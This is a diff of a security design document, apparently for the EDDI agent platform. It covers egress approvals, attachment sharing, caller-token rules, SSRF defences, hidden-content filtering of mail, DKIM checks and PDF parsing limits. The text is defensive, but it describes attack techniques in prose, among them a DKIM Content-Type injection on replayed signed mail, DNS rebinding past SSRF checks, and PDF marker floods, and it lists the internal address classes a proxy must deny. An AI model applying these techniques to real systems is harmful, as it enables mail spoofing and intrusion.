+**Upgrade note: pointing parameters.** A restricted provider whose `modelId`, region, endpoint, profile, deployment or credential parameter reads a `${vars:…}`, or a template reading `vars`, that an editor can write no longer builds its model. The same applies to its `accessToken`, `organizationId`, `customHeaders`, `customQueryParams` and `customParameters`, which also need an administrator to change once stored. At startup EDDI logs a `[LLM-PROVIDER]` warning naming affected LLM, agent, group and knowledge-base configurations (current version; a knowledge base through its `companionText` model) with the parameter and the variable. The warning is a help, not an inventory: it names at most 50, reads only current versions (a deployment may run an older one), stops listing a kind after 100 000 documents, and says when it is incomplete. The complete signal is the refusal when a model is built, logged as `Restricted LLM provider '…' not built`. Fix each one by writing the value literally, or by moving it to a `platform.*` variable, then redeploy. Until then the LLM task or cascade step fails; a cascade judge fails the cascade before any step runs, unless `heuristic.fallbackWhenJudgeUnavailable=true`; a tool-response summary falls back to truncation; a `documents.bridge` model is not called and the figure or recording stays a placeholder; a knowledge base's `companionText` model stops the source run at the first image it should describe: what is indexed stays, and the remaining files, text documents included, wait. After the fix, start the affected sources with **Run now** unless they have a schedule. A conversation start that hits the refusal answers `422 agent_misconfigured`. Only an `eddi-admin`, or an `eddi-editor` with VIEW on the agent, reads the provider and parameter; everyone else is told that the configuration cannot run. Deployments with workspaces enforced are affected only where a reference names another tenant than `default`.
 
 ### RestAgentManagement Gate
 
@@ -574,11 +641,10 @@ Tool *arguments* are governed at the tool-execution layer, tool *results* by the
 
 ### Egress needs an approval the designer cannot switch off
 
-> **Status: the mechanism ships, the rules do not yet.** No tool source registers a mandatory rule in this revision, so
-> the hook currently gates no tool: an `exempt` tool, or one with no approvals configured, runs without a human check.
-> The rules for file egress and team-library additions arrive with the tool sources that carry those arguments. Until
-> then, control outbound file tools with the ordinary tool approvals and by choosing which tools an agent gets.
-> What follows describes the behaviour once a rule is registered.
+> **What is covered.** Three tool sources register a rule: an A2A peer call that sends files, adding a document to a
+> team library, and a handoff that adds files to a team's library. Every other tool, an `exempt` one included, follows
+> only the ordinary tool approvals: control it with those and by choosing which tools an agent gets.
+
 A tool call that carries a file out of the deployment, or adds a document to a team library, must pause for a human even when the agent designer marked the tool `exempt` or configured no approvals at all. The tool approval gate cannot express that — it matches a call by name, never by its arguments — so the engine has a separate, server-side hook: **mandatory, argument-aware approvals** ([HITL — Mandatory approvals](hitl.md#mandatory-approvals)). Design points for a security review:
 
 - **Server code decides, not configuration.** A rule is attached by the tool source that built the tool and sees the call's arguments; no agent config can remove it. A rule that throws gates the call for the conversation user's confirmation, and a source whose rules cannot be built loses its tools for the turn.
@@ -591,7 +657,7 @@ A tool call that carries a file out of the deployment, or adds a document to a t
 
 - **Designer opt-in** (the peer's `files.allow`), and **an approval to ask for**: tool HITL on and the agent's *effective* tool-approval config with a non-empty `requireApproval`. Without the latter the `attachments` argument is not even offered (design question Q5: unavailable, not operator-overridable).
 - **The approval itself.** The tool's mandatory rule (`file-egress`, `ANY_PERMITTED_APPROVER`) pauses every call whose `attachments` is non-empty — or unreadable: the rule and the executor share one strict parser, which also refuses duplicate keys, so the paused call and the executed call cannot be read differently. The gate then refuses unless the call is running as the approved execution of a mandatorily gated call (`ApprovedCallScope.attribution()`), so a call that reached the executor any other way sends nothing.
-- **Per file, on the root:** an exact listed name (never a listing number), a whole file (no page ranges yet), not withheld, readable, and owned by this conversation or its own user. A file another user owns never leaves; a team file only with the team's `allowExternalShare`, which defaults to refusing until the team library ships it. One refusal refuses the call: an approver approved the call with every file it names.
+- **Per file, on the root:** an exact listed name (never a listing number), a whole file (no page ranges yet), not withheld (when the store cannot say which files are, the whole call is refused), readable, and owned by this conversation or its own user. A file another user owns never leaves; a team file only when the operator's `eddi.documents.team-library.allow-external-share` and the team's own `allowExternalShare` both allow it (both default to refusing). One refusal refuses the call: an approver approved the call with every file it names.
 - **Bounded:** the peer's media types, `eddi.attachments.max-per-turn` files and `eddi.a2a.files.outbound.max-bytes-per-call` bytes per call (a peer may only lower it), checked on the listed sizes and again on the loaded bytes.
 - **Inline bytes only.** There is no code path that puts a URL into an outbound file part, so no peer is ever handed a link into this deployment. A pre-0.2 peer gets no files at all.
 - **Recorded** in the conversation's audit ledger (`attachment.egress`: destination, media types, sizes, approver; no names, refs or bytes) and counted in `eddi_a2a_files_total{direction="outbound"}`.
@@ -603,13 +669,13 @@ A tool call that carries a file out of the deployment, or adds a document to a t
 A stored attachment's `storageRef` is a capability: whoever holds it, and a conversation that may read it, can have its bytes forwarded to a model. So a model never handles one. Every path that hands a file from one conversation to another (today the nested-group pass-through; delegation, group tasks, handoff, A2A and MCP as they gain file arguments) goes through `AttachmentShareService`, which enforces one rule. The service has two entry points: `share()` does the whole job, while the nested-group pass-through today asks only its read check (`whyNotReadable()`) and grants access itself, so the bounds and the audit and metrics entries below apply to callers of `share()` and not (yet) to that pass-through:
 
 - **Names in, capabilities never.** A model names entries of its *own* conversation's listing — the files `IAttachmentStore.listAccessible` returns for it (owned or granted), minus the ones it withholds because an input guardrail refused the turn they came with. It never supplies a `storageRef`, a source conversation or a target conversation: the source is the conversation the tool is bound to, the target one that server code created.
-- **The listing is checked, not trusted.** A listing records the conversation it was built for and the files that conversation withholds. A share is refused when the listing was built for another conversation, when the file is withheld (even in a listing assembled by hand), and when the source can no longer read the file (`mayRead`: owner or grantee) — so a stale or foreign listing widens nothing. Each is refused as `not found`, the same answer as a file that does not exist, and the file's name is not echoed.
+- **The listing is checked, not trusted.** A listing records the conversation it was built for and the files that conversation withholds. A share is refused when the listing was built for another conversation, when the file is withheld (even in a listing assembled by hand), and when the source can no longer read the file (`mayRead`: owner or grantee) — so a stale or foreign listing widens nothing. While the store cannot say which files are withheld, no listing is built and every name is refused with a request to try again. Each of the others is refused as `not found`, the same answer as a file that does not exist, and the file's name is not echoed.
 - **Bounded.** Files per share, shares per turn (counted on the conversation's step, so a model cascade cannot multiply it) and a hop limit; a refusal uses no slot. Parts of a file cannot be shared yet.
 - **Recorded.** Each share is one audit entry (`taskId` `attachment.share`) in the *source* conversation's ledger — target conversation and agent, reason, MIME type, size; no bytes, no file name and no `storageRef`, because the entry is returned to its owner and a reference is a capability — and `eddi_attachment_shared_total{path}` / `eddi_attachment_share_refused_total{reason}`.
 
 A grant is on the file's root and lets the receiving conversation read the whole file through `readAttachment`. See [attachments-guide.md → Sharing between agents](attachments-guide.md#sharing-between-agents--the-rule).
 
-**Delegation** (`converse_with_agent` with `attachments`, opt-in per agent with `documents.sharing.delegation`) calls `share()`. Its target is the conversation the call starts, or one the calling conversation started earlier, as recorded on its own steps (`delegation:started`). A model-supplied `conversationId` it did not start gets no file, even when the same user owns it: ownership says nothing about which agent sits behind the conversation now. The hop count travels in the reserved context key `attachmentShareDepth`, and the sender's hop limit in `attachmentShareDepthMax` — a delegate applies the stricter of that and its own `maxDepth`, so a looser delegate cannot carry a file further than the agent that first shared it allowed. Clients can set neither unless an operator permits `attachmentShareDepth`, which permits its extension too (`eddi.conversation.client-context.permitted-reserved-keys`). A delegate that can read a file and also holds outbound tools can still send its text elsewhere; which tools such an agent gets is the designer's control.
+**Delegation** (`converse_with_agent` with `attachments`, opt-in per agent with `documents.sharing.delegation`) calls `share()`. Its target is the conversation the call starts, or one the calling conversation started earlier, as recorded on its own steps (`delegation:started`). A model-supplied `conversationId` it did not start gets no file, even when the same user owns it: ownership says nothing about which agent sits behind the conversation now. The hop count travels in the reserved context key `attachmentShareDepth`, and the sender's hop limit in `attachmentShareDepthMax` — a delegate applies the stricter of that and its own `maxDepth`, so a looser delegate cannot carry a file further than the agent that first shared it allowed. Clients can set neither unless an operator permits `attachmentShareDepth`, which permits its extension too (`eddi.conversation.client-context.permitted-reserved-keys`). The same holds for `delegate_to_group`: every member turn of the discussion it starts carries the consumed hop count and the ceiling in those same context keys, so a group member cannot carry a file further than the agent that handed it to the group allowed. A delegate that can read a file and also holds outbound tools can still send its text elsewhere; which tools such an agent gets is the designer's control.
 
 ---
 
@@ -663,7 +729,7 @@ Keycloak decodes Base64 before any login too. Code running in the EDDI process c
 | --- | --- | --- |
 | `labsai/eddi` | OpenJDK 25.0.5.1 (UBI 10 `openjdk-25-runtime:1.24-21`, confirmed with `java -version`), fixed | `-XX:-UseBASE64Intrinsics` on `JDK_JAVA_OPTIONS` |
 | Demo image | Temurin 25.0.5.1+2, fixed | The same flag on the `java` ENTRYPOINT |
-| Keycloak 26.8.2, pinned by digest (compose `auth` overlay, Helm, kustomize `auth` overlay) | OpenJDK 21.0.13.1 (confirmed with `java -version`), fixed | `JAVA_OPTS_APPEND=-XX:-UseBASE64Intrinsics` |
+| Keycloak 26.8.4, pinned by digest (compose `auth` overlay, Helm, kustomize `auth` overlay) | OpenJDK 21.0.13.1 (confirmed with `java -version`), fixed | `JAVA_OPTS_APPEND=-XX:-UseBASE64Intrinsics` |
 
 Images built before these pins (every EDDI image up to and including 6.7.0, Keycloak 26.8.0, and any `26.8.2` pulled before 2026-11-19, when that tag was rebuilt) carry a vulnerable JDK.
 
@@ -711,9 +777,11 @@ fails the call loudly rather than degrading quietly:
 
 | Control | Behaviour |
 | ------- | --------- |
+| **Author-written chain only** | With authorization on, the token is released only from a turn whose agent version and running workflow version were both saved by `eddi.caller-identity.author-roles` (the store-owned `callerTokenAuthor` mark), and only those roles may save a workflow or agent that runs a `${caller:token}` configuration — not just the configuration itself. A version stored before this check carries no mark and releases nothing until an author saves it again, unless `eddi.caller-identity.grandfather-pre-upgrade-versions=true` accepts such versions deliberately (which reopens the gap for any chain an editor assembled before the upgrade); a startup warning lists the affected agents. See [Who may assemble around it](httpcalls.md#who-may-assemble-around-it). |
 | **Same-origin only** | The token is released only when the outbound call targets the exact `scheme://host:port` the caller addressed. That origin comes from the inbound request, never from configuration — so an agent config naming a third-party host cannot exfiltrate the token, and no allow-list is required for this to hold by default. |
 | **Headers only** | A token reference in a query parameter, request body or request path is rejected — only a header is ever substituted. `${caller:userId}` is permitted in headers and query parameters. |
 | **Authenticated turns only** | The identity is captured from the request driving the turn. Scheduled jobs and triggers have no caller and cannot satisfy the reference. |
+| **Not in a shared group discussion** | A turn that answers into a [discussion other people take part in](group-conversations.md#discussions-other-people-take-part-in), or one whose participants cannot be read, gets no token (metric outcome `shared_discussion`). |
 | **Fails closed** | An unsatisfiable reference throws rather than resolving to an empty string, which would send `Bearer ` and surface downstream as a confusing `401`. |
 | **Never persisted** | Resolution happens while building the request; `RequestRedactor.redactRequestMap` redacts the URI, headers, query parameters and body before the request is written to conversation memory. |
 
@@ -754,6 +822,22 @@ redirect hop. The fetch sends no credentials, refuses a URI with user info or a
 scheme other than `http`/`https`, and reads at most
 `eddi.attachments.max-size-bytes`. The peer learns only that the URI could not be
 fetched, never why. See [A2A — file parts](a2a-protocol.md#file-parts).
+
+An **upload by URL** (`POST /conversations/{id}/attachments/from-url`, only with
+large uploads on — `eddi.attachments.large.max-size-bytes` above `0`) is the
+same case again: the caller chooses the URL. It is fetched through `OutboundHttp`
+with the `default` profile, so `SsrfPolicy.STRICT` applies to the URL and every
+redirect hop; only `http`/`https`; the body is capped at the large limit and
+written to the document work directory, whose disk budget it reserves first;
+the response's `Content-Type` is ignored and the file judged by its first bytes
+(PDF only by default); each user may run
+`eddi.attachments.large.max-concurrent-url-fetches-per-user` (1) fetches at once
+per instance. Both this limit and the disk budget are the instance's own: the
+user's storage quota is reserved only after the download, so it bounds what is
+stored, not what a user may be fetching on several instances at once. The URL is
+logged without its query. Large multipart uploads keep the 411 refusal of chunked
+bodies, and their body limit is raised for the upload route only. See
+[Large uploads](attachments-guide.md#large-uploads).
 
 Server-Side Request Forgery (SSRF) occurs when an attacker tricks a server-side application into making requests to internal services. EDDI prevents this with `UrlValidationUtils.validateUrl(url)`:
 
@@ -808,7 +892,9 @@ Server-Side Request Forgery (SSRF) occurs when an attacker tricks a server-side 
 > captured from user input, so without validation of the rendered host the
 > chatting user could pick loopback — EDDI's own admin API included. A
 > `${vars:…}` reference in the host is still accepted: its value is set by an
-> operator. Templating the *path* or query is unaffected.
+> operator. Templating the *path* or query is unaffected; a value in the path may
+> not make a segment read `.` or `..` (see
+> [Values in the request path](httpcalls.md#values-in-the-request-path)).
 >
 > **Keep internal APIs with protection on** by listing them:
 >
@@ -1025,7 +1111,8 @@ The checks above resolve the host; the HTTP client then resolves it **again** to
 | httpcalls (Vert.x client, `HttpClientModule`) | Before a byte of the request is written, the address the connection **actually reached** is checked — first request, pooled connection and every redirect hop alike. A metadata or link-local peer is refused always; with `eddi.security.ssrf-protection.enabled=true`, a loopback, private or internal peer is refused unless the request's host is on `eddi.security.ssrf-protection.allowed-hosts`. With protection off, a redirect hop may connect to a private or loopback peer only when the hop before it connected to that same class (or the host is allow-listed) — the "no step into a more private class" rule, applied to the connected peer as well as the name. | Nothing for the address check |
 | `OutboundHttp` on the Vert.x engine (`eddi.http.outbound.<profile>.engine=vertx`; the `apicalls` profile's default, which nothing sends through yet) | As on the JDK engine below, **plus** the address the connection actually reached is checked before a byte of the request is written, on every hop and every pooled connection: a `STRICT` hop refuses a loopback, private, link-local or metadata peer, a `METADATA_ONLY` hop a metadata or link-local one (`ConnectedPeers`). The request fails and its connection is closed, which evicts it from the pool, so no later request is sent over it; a pooled connection is checked again by each request it is handed to. | Nothing for the address check — except through a forward proxy, whose connection's peer is the proxy; there only the post-exchange recheck applies |
 | `OutboundHttp` (LLM tools, crawler, attachments, A2A, OpenAPI specs) | The hop's check runs a second time once the response headers are in. The connection's own lookup is the one the cache now holds, so a target that has turned private, or into the metadata service, is refused and its response discarded before it reaches the caller or a redirect. | The request itself was sent (a blind request, no response). An exchange slower than the cache lifetime, or `networkaddress.cache.ttl=0`, defeats the second look; EDDI logs a warning at startup when the cache is disabled. A pooled connection opened under a laxer policy for the same host is not re-checked |
-| LLM providers and embedding models (langchain4j JDK client, `BoundedJdkHttpClient`) | Models are cached for as long as they are used, so the endpoint is validated when the model is built **and** again before every request the cached client sends (OpenAI, OpenAI-compatible presets, Ollama, Anthropic, Gemini, Mistral; OpenAI, Ollama, Gemini and Mistral embeddings; the Chroma vector store). | The same cache-expiry window as any pre-connect check. Providers built on their own SDK transport (Azure, Bedrock, Vertex, Oracle, Hugging Face; the other embedding providers) and the other vector stores are checked at build time only. A MongoDB Atlas store's checks cover the hosts its connection string names and its `proxyHost`; replica-set members the driver discovers from those seeds are not re-checked, so list only seeds you trust. Its credential must be a user name and password (`SCRAM-SHA-1`, `SCRAM-SHA-256`, `PLAIN`): `MONGODB-OIDC`, `MONGODB-AWS`, `GSSAPI` and `MONGODB-X509` would authenticate with the EDDI host's own cloud, Kerberos or certificate identity to whatever server the string names, so they and any `authMechanismProperties` are refused. An existing knowledge base that uses one stops working until it uses a password, or until an administrator lists the mechanism in `eddi.rag.mongodb-atlas.allowed-auth-mechanisms` |
+| LLM providers and embedding models (langchain4j JDK client, `BoundedJdkHttpClient`) | Models are cached for as long as they are used, so the endpoint is validated when the model is built **and** again before every request the cached client sends (OpenAI, OpenAI-compatible presets, Ollama, Anthropic, Gemini, Mistral; OpenAI, Ollama, Gemini and Mistral embeddings; the Chroma vector store). | The same cache-expiry window as any pre-connect check. Providers built on their own SDK transport (Azure, Bedrock, Vertex, Oracle, Hugging Face; the other embedding providers) and the other vector stores (pgvector, Qdrant, Elasticsearch) are checked at build time only, and so is the `proxyHost` of a MongoDB store: the client looks the name up again when it connects. A MongoDB Atlas store's hosts are checked when the driver connects as well (next row). Its credential must be a user name and password (`SCRAM-SHA-1`, `SCRAM-SHA-256`, `PLAIN`): `MONGODB-OIDC`, `MONGODB-AWS`, `GSSAPI` and `MONGODB-X509` would authenticate with the EDDI host's own cloud, Kerberos or certificate identity to whatever server the string names, so they and any `authMechanismProperties` are refused. An existing knowledge base that uses one stops working until it uses a password, or until an administrator lists the mechanism in `eddi.rag.mongodb-atlas.allowed-auth-mechanisms` |
+| A MongoDB vector store (`mongodb-atlas`, the MongoDB driver) | The driver does not look names up itself: EDDI is its address resolver. Each host — one written in the connection string, one an SRV record names, a replica-set member — is looked up **once**, every address of the answer is held to the policy for the port being dialled (an `allowed-hosts` entry written as `host:port` opens that port and no other), and the driver connects to exactly those addresses. | For these hosts nothing: there is no second lookup. The store's `proxyHost` is the exception: it is checked as a destination when the store is built, but the driver looks its name up again when it opens a connection, as the clients of pgvector, Qdrant and Elasticsearch do. The driver hands the proxy the names of the MongoDB hosts, and the proxy looks them up: EDDI checks the hosts written in the connection string once, with its own lookup, when the store is built, and does not see the addresses the proxy connects to, nor check the hosts an SRV record or a replica set names. **The proxy must enforce the destination policy itself**, as for the forward proxy in the next row. Write the proxy as an IP address, or use a name whose DNS you control. |
 | Any path through the forward proxy (`eddi.http.outbound.proxy.*`) | None of the above can help: the proxy resolves the target name itself and connects wherever its own answer points, so EDDI's checks — and the post-exchange recheck, which looks up the target host itself — rest on a lookup the proxy need not share (split-horizon DNS, or a rebinding name answering the two resolvers differently). EDDI logs a `WARN` at startup when a proxy is configured while `eddi.security.ssrf-protection.enabled=true`. | Everything: **the proxy must enforce the egress deny list itself** — loopback, private, CGNAT (`100.64.0.0/10`), link-local, unique-local and the cloud metadata addresses listed above. Proxy routing is unchanged |
 | MCP servers (langchain4j transport on `BoundedJdkHttpClient`, `McpToolProviderManager`) | The server URL is validated on every discovery, a cache hit included, and again by the transport's HTTP client before each request — handshake, `tools/list`, every tool call — is sent. The same client caps each response at `eddi.llm.max-response-bytes`, and a paginated listing at `eddi.mcp.list.max-pages` pages, `eddi.mcp.list.max-items` entries and `eddi.mcp.list.deadline-ms` (see [MCP Client](mcp-client.md#what-is-governed)). | The same cache-expiry window as any pre-connect check; the transport exposes no connected address to check after the fact |
 
@@ -1112,17 +1199,45 @@ For Angus Mail, `angusProperties(endpoint)` installs the pinned factory for both
 its own), requires STARTTLS where it is used, and keeps `ssl.checkserveridentity` on. Callers add only their
 authentication settings, never `*.ssl.trust`, socket-factory, proxy or SOCKS properties.
 
-The mail core it serves (`engine/mail`) treats every message as untrusted: size, header, nesting, part and
-attachment limits are enforced before the work they bound, executables never carry content, archives are never
-expanded, HTML is converted with hidden content removed (`display:none`, `hidden`, zero opacity, zero-size or
-transparent text, text the colour of its background, off-screen positioning, comments, and `<style>` hiding
-rules, including those inside `@layer`, `@supports` and screen-wide `@media` blocks but not those behind a media
-feature such as `(max-width:600px)`, where responsive mail hides its alternate copy — `HiddenContentFilter` in
+The mail core it serves (`engine/mail`) treats every message as untrusted: size, header (the message's own block,
+each MIME part's and all parts' together), nesting, part and attachment limits are enforced before the work they
+bound, a parse that fails halfway refuses the message instead of reaching the caller as an unexpected error, executables never carry content,
+archives are never expanded, HTML is converted with hidden content removed (`display:none`, `hidden`, zero opacity, zero-size or
+transparent text, a mask of transparent gradients, also when a style rule sets that size or colour and nothing on the element or below it sets another,
+elements scaled to nothing, a box whose `height`, `width`, `block-size` or `inline-size`, or maximum of these, is zero and that cuts off its text (any `overflow` but `visible`, `contain` with paint containment, or a `clip-path`; size containment without a height counts as zero, and a height in `%`, `em` or `calc()` is left out there; a table and its parts grow with their text, and only `overflow:hidden` counts for them), unless a `min-height` or `min-width` of more than 10px in `px` or another absolute unit makes room and no rule sets another one for the element (a minimum in `%`, `em`, `vw` or by the content does not count), text the colour of its background (set by inline styles, attributes or style rules; where a block that may not apply sets a colour, each colour the text
+or its background can have counts, and more than 16 of them hide the text; the colours of style rules are read in mail mode only; `lab()`, `lch()`,
+`oklab()`, `oklch()`, `hwb()`, `color()` in sRGB and Display P3, the light colours of the system such as `Canvas` and `WindowText`, `light-dark()`, and `var()` by every value the
+message gives the variable and its fallback, also inside a colour function, are worked out; any other computed colour, such as `color-mix()` or `rgb(from …)`, can be any colour, so the text is hidden.
+The values of a variable are collected for the whole message: where a class chooses between two themes, each value counts for every element that uses the variable. A `var()` can be any colour
+when the message uses `@property`, writes a backslash in the name of a variable, sets it in two spellings that differ only in case, gives it more than 16 values, or leads to more than 16 combinations in one colour;
+a translucent colour counts mixed with what is behind it, and `color`, `bgcolor` and the `text`, `link` and `vlink` of `<body>` are read by HTML's rules for legacy colours),
+off-screen positioning (an offset together with the position in the same declaration block), comments, and `<style>` hiding rules, including those inside `@layer`, screen-wide `@media` blocks and `@supports` blocks, unless their condition is known not to hold (known are the short terms mail uses, answered as WebKit and Blink do on a desktop, so a block for iOS alone, such as one for `-webkit-touch-callout` or `-webkit-overflow-scrolling`, is ignored; in a block with any other condition, what hides counts and what shows does not), but not those behind a media
+feature such as `(max-width:600px)`, where responsive mail hides its alternate copy; a rule whose selector cannot be judged, such as `:has()`,
+or that stands in a nested rule, `@container` or `@scope`, applies to nothing, so that visible text is not lost; `display` follows the
+cascade, so a stronger rule shows an element again, also one with the `hidden` attribute, but of two rules in different cascade layers the
+hiding one counts; an animation never shows hidden text again, as many mail programs run none; limits of the size check: a flex
+pane that starts at zero and grows (`flex:1;height:0;overflow:auto`) is left out, also in an uploaded page, a logical size of zero counts for both
+sides, `overflow-clip-margin` is not read, nor is a mask that hides by its brightness (`luminance`) with opaque colours; over a
+background picture or gradient that surely lies behind all of the text a text colour hides nothing: its size is `auto`, `cover`, 100% or more, or it repeats (an image set to `contain` has to repeat, a gradient fills the box);
+its place is a keyword, 0 or a percentage from 0 to 100 on each axis on which it does not repeat; every colour of a gradient differs from the background and the text; and
+a colour set along with an image, other than a gradient, counts, as it is what shows until the image is loaded; a background of more than 64 layers is not read, and hides the text; class names and ids are compared with regard to case, as a browser does but in quirks mode — `HiddenContentFilter` in
 mail mode; web and file ingestion use its conservative page mode, which keeps
 script-revealed content and drops only comments, 1px text, transparent text and explicitly same-coloured text),
 a `multipart/alternative` whose plain and HTML parts say different things is flagged `ALTERNATIVES_DIVERGE`, and
 the plain-text renderer refuses any header value containing a line break. Every one of these passes is linear in
-the input — style blocks are read by a single forward scan, never by a backtracking regular expression.
+the input — style blocks are read by a single forward scan, never by a backtracking regular expression, folded
+headers are unfolded in one pass, Outlook's quoted header block is found by one scan for its labels, hidden elements
+are removed together, matching style rules and reading backgrounds, gradients by their colour stops, is counted in steps with one limit for all HTML parts of a message (over it the message is
+refused as `TOO_COMPLEX`, the same way on every machine; a page or file over the same limit fails with a reason), and a long address list is read in one pass with the entries the mail library finds in a short
+one, up to 2,000 for `To`, 2,000 for `Cc` and 50 for `Reply-To` (each on its own, so one header cannot use up what
+another needs); a message with more is flagged `ADDRESS_LIST_TRUNCATED`. Plain text is cut at
+`eddi.email.max-plain-characters` (a million; all text parts together, flagged `TEXT_TRUNCATED`) before it is split
+into lines or words, as the HTML is cut at `eddi.email.max-html-characters` before it is parsed. Addresses are
+compared in lower case, in every script, and a letter outside ASCII never becomes an ASCII one. A file name is read as
+mail programs read it: without the quotes it needs up to the next semicolon (`filename=My File.pdf`), and in quotes up
+to the closing one, whatever follows. An executable is recognised by the ending of that name, by the declared type or
+by the first bytes of its content. Two kinds of `Content-Type` must be well-formed all the same: a multipart type, and
+one that makes the message itself an enclosed message. The signature check below reads them the same way.
 
 ---
 
@@ -1142,7 +1257,7 @@ authenticated.**
 | `l=` refused | A body-length limit lets anyone append unsigned text to a signed mail and keep the signature valid; a signature carrying `l=` fails |
 | Header selection | Bottom-up per RFC 6376 §5.4.2; a name listed in `h=` more often than the header occurs binds its absence (over-signing), so a header added later breaks the signature. A signature must cover `From` |
 | One `From`, one mailbox | Exactly one `From` field with one mailbox, counted on the raw bytes as well as by the parser. A second `From` added above a once-signed one is not hashed — the signature still verifies — and many clients display it, so such a message is `FAIL` whatever its signatures say. The same holds for a duplicated `Subject`, `Date`, `Message-ID`, `In-Reply-To`, `References`, `Reply-To`, `Content-Type`, `Content-Transfer-Encoding` or `MIME-Version` |
-| Body headers signed | No `Content-Type`, `Content-Transfer-Encoding` or `MIME-Version` may occur more often than the aligned signature's `h=` lists it. Without this, whoever holds someone's signed mail — a reply in which they had the victim quote a text carrying a MIME boundary and a part — could prepend `Content-Type: multipart/mixed; boundary=…`: the body hash and signature still verify, the mail library reads the topmost `Content-Type`, and EDDI would run the attacker's part as the victim's words. Gmail leaves `Content-Type` out of `h=`, so its one instance can be *replaced*. Then, by default, a `message/*` type refuses the pass and a `multipart/*` type passes only when the signed body's first non-blank line is exactly `--<its boundary>` (no preamble): a replacement with an attacker's boundary fails unless the signed body already begins with that delimiter, and one keeping the boundary only re-labels the signer's own parts. `eddi.email.dkim.require-signed-content-headers=true` is the hardened rule (an unsigned multipart `Content-Type` or non-identity transfer encoding refuses the pass), for deployments whose senders all sign `Content-Type`, such as Microsoft 365 |
+| Body headers signed | No `Content-Type`, `Content-Transfer-Encoding` or `MIME-Version` may occur more often than the aligned signature's `h=` lists it. Without this, whoever holds someone's signed mail — a reply in which they had the victim quote a text carrying a MIME boundary and a part — could prepend `Content-Type: multipart/mixed; boundary=…`: the body hash and signature still verify, the mail library reads the topmost `Content-Type`, and EDDI would run the attacker's part as the victim's words. Gmail leaves `Content-Type` out of `h=`, so its one instance can be *replaced*. Then, by default, a `message/*` type refuses the pass and a `multipart/*` type passes only when the signed body's first non-blank line is exactly `--<its boundary>` (no preamble): a replacement with an attacker's boundary fails unless the signed body already begins with that delimiter, and one keeping the boundary only re-labels the signer's own parts. A single-part type is refused too when the signed body begins with a MIME delimiter, or holds a delimiter line directly followed by a `Content-` header line within its first 64 KB (a preamble before the first part): a genuine multipart relabelled `text/html` would be read as one part, its quoted text losing the line structure that marks it as quoted, and a quoted `@mention` would address and route the mail. `eddi.email.dkim.require-signed-content-headers=true` is the hardened rule (any unsigned `Content-Type`, or an unsigned non-identity transfer encoding, refuses the pass), for deployments whose senders all sign `Content-Type`, such as Microsoft 365 |
 | Signature age | `eddi.email.dkim.max-signature-age` (default 7 days): at the delivery instant the signature's `t=` — or, without one, the `Date` it signs — may be no older. A signature with neither is not an aligned pass, nor is one whose signed Date (without `t=`) is more than an hour ahead of the delivery instant — a far-future Date would never grow too old. A mail whose Message-ID is unsigned or missing is deduplicated on its signature (the domain and the decoded `b=` bytes, so respelling `b=` does not change the key). Anyone can deliver a genuine signed mail to the mailbox again; this bounds how long a copy runs as its author. `0` disables it |
 | Only signed headers steer | An aligned pass carries the headers its signature covers (every instance signed), and the email channel applies them (`InboundMail.signedView`): an unsigned `Subject` is no subject (no trigger-word routing, not shown to the agent), only the signed instances of `To`/`Cc` count (no plus-tag from an added `To`), an unsigned `Reply-To` is never a reply target. `In-Reply-To`, `References` and `Date` are read even unsigned — Gmail does not sign the thread headers, and a continuation already requires the authenticated sender to be the conversation's own, so a forged id can only put the mail into its sender's own earlier conversation. A mail whose `Message-ID` is unsigned is also deduplicated on its signature, so a copy under a new Message-ID is refused (`duplicate:replayed_signature`). The loop guard reads every header: those only ever refuse a mail |
 | Residual | (1) A single-part signed mail from a signer that does not sign `Content-Type`, whose body begins at byte 0 with attacker-quoted text that is a MIME delimiter: the type can then be swapped to `multipart/*` with that boundary. (2) The charset or text subtype of a single unsigned non-multipart `Content-Type`, and an unsigned transfer encoding by default, can be changed — the signed bytes are re-decoded, no part is added. (3) The integration's own address need not appear in the signed `To`/`Cc` (distribution lists, aliases and BCC deliver without it); the signature age and the digest dedup bound a replay instead |
@@ -1164,6 +1279,9 @@ authenticated.**
 - **Forwarded and mailing-list mail** usually breaks or replaces the original signature: a list that rewrites the
   subject or adds a footer gives `FAIL`, one that re-signs as itself gives `PASS_UNALIGNED`. **ARC is not
   evaluated**, so such mail is not authenticated.
+- It does not say **whom the mail was written to**: a signed mail stays valid wherever it is delivered. An email
+  integration gives a mail whose signed `To`/`Cc` does not name it no extra rights of a sender role, and
+  `requireSignedRecipient` refuses it ([Mail written to somebody else](email-integration.md#mail-written-to-somebody-else)).
 - `temporary=true` means a DNS failure or the lookup budget prevented a check; trying the same message again later
   may authenticate it.
 
@@ -1288,7 +1406,7 @@ Object streams fall under the same cap, before their header is read. PDFBox read
 
 `BoundedPdfLoader` also refuses a file that chains more than **1,000** cross-reference sections through `/Prev`: a genuine file has one per incremental save, and each section costs heap even when it holds no entry. The structure reader, the slice builder and every window of a large PDF read from disk (`PdfWindowReader`) parse through the same loader and check after reading for a refusal PDFBox swallowed, so no reader of an untrusted PDF calls `Loader.loadPDF` directly.
 
-One path is bounded by the file's size rather than by this cap: when a damaged file is repaired leniently, PDFBox first collects the `N 0 obj` markers it finds by scanning the file in maps of its own, and only then hands them to the resolver. A file packed with tiny objects can therefore cost a multiple of its own size before it is refused, which the upload size limit bounds.
+PDFBox's lenient repair is held to the same cap. The repair scans the whole file for `N 0 obj` markers and keeps what it finds in maps of its own before it hands anything to the resolver, and it runs not only for a broken table: an intact file triggers it as soon as a page names an object the table lacks, after the resolver is gone, so that path was never refused at all. Before a lenient parse, `BoundedPdfLoader` counts in one pass the markers that scan could store an entry for: `obj` after whitespace for its object map and, counted apart, `xref` after whitespace and `/XRef` for its lists of table offsets. A file with more than 500,000 of either is refused. The repair also adds the objects that object streams list to its map. Those have no marker and are held by the separate `/N` total, so that map can reach about twice the cap, not more. Most files have no more markers than table entries and are unaffected, but a file can have more: old object bodies no table lists any longer, an embedded PDF stored uncompressed, or a stray `obj` in uncompressed content. Such a file is refused past 500,000 markers even if its table is small. In a standalone measurement, a 20 MB file of markers behind one dangling reference used to load and hold about 150 MB; it is now refused in under 0.1 s. A file just under the cap still loads: a full rebuild of about 480,000 objects holds about 170 MB, which fits a 256 MB heap with little room and is what the cap itself allows.
 
 ---
 
@@ -1310,7 +1428,7 @@ Every size is checked as PDFBox reads it, because a check on one number and an a
